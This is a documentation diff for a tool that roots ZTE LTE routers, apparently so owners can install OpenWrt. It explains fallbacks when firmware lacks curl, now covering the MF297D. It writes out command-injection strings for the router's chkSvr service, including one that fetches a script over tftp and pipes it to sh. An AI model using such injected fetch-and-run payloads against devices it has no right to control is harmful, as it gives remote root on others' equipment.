@@ -94,7 +94,7 @@ Both `zte2wrt` and [scripts/mf289f_root.py](../scripts/mf289f_root.py) implement
 
 Some firmware differs. `zte2wrt` handles these cases on its own, `mf289f_root.py` does not:
 
-- **No `curl` (MF297D1):** If no callback arrives, the tool sends `x;type curl;#` and `x;type tftp;#`. `chkSvr` answers `d1 00` for a command that exists and `d1 ff` for a missing one. With `tftp` present, the payload becomes `x;tftp -gl- -ra <pc-ip> <random-port>|sh;#` and the output returns through `tftp -pl-`, so the firewall must allow UDP from the router. This is enough for a device report. Backup and installation still need `curl`.
+- **No `curl` (MF297D, MF297D1):** If no callback arrives, the tool sends `x;type curl;#` and `x;type tftp;#`. `chkSvr` answers `d1 00` for a command that exists and `d1 ff` for a missing one. With `tftp` present, the payload becomes `x;tftp -gl- -ra <pc-ip> <random-port>|sh;#` and the output returns through `tftp -pl-`, so the firewall must allow UDP from the router. The report and the backup of the MF297D work this way, the installation still needs `curl`.
 - **Web API only over HTTPS (MF297D B18):** If plain HTTP brings no answer, the tool uses the same API over HTTPS. It accepts the router's self-signed certificate, which does not name the router's address.
 
 For Stage 1, the same root transport invokes the normal relay wrapper. It downloads the verified script and image into /tmp, checks both MD5 values again, and runs the flash script with output redirected to a local RAM log. If the outer connection drops, the flasher waits for the separate completion report. Without a verified result, keep power connected and check the router state before proceeding.
